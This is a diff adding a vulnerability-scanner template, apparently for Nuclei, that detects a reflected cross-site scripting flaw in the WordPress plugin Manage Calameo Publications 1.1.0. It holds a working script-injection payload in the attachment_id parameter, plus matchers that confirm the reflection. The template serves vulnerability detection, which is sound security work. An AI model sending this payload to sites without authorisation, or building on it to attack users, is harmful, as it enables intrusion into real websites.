@@ -1,0 +1,33 @@
+id: calameo-publications-xss
+info:
+  name: WordPress Manage Calameo Publications 1.1.0 - Cross-Site Scripting
+  severity: medium
+  tags:
+  - wordpress
+  - wp-plugin
+  - xss
+  - wp
+  - wpscan
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/wp-content/plugins/athlon-manage-calameo-publications/thickbox_content.php?attachment_id=id%22%3E%3Cscript%3Ealert%28document.domain%29%3C%2Fscript%3E%26'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - ath_upload_calameo_publication(id\"><script>alert(document.domain)</script>&)
+  - type: word
+    part: header
+    condition: or
+    words:
+    - text/html
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - wordpress
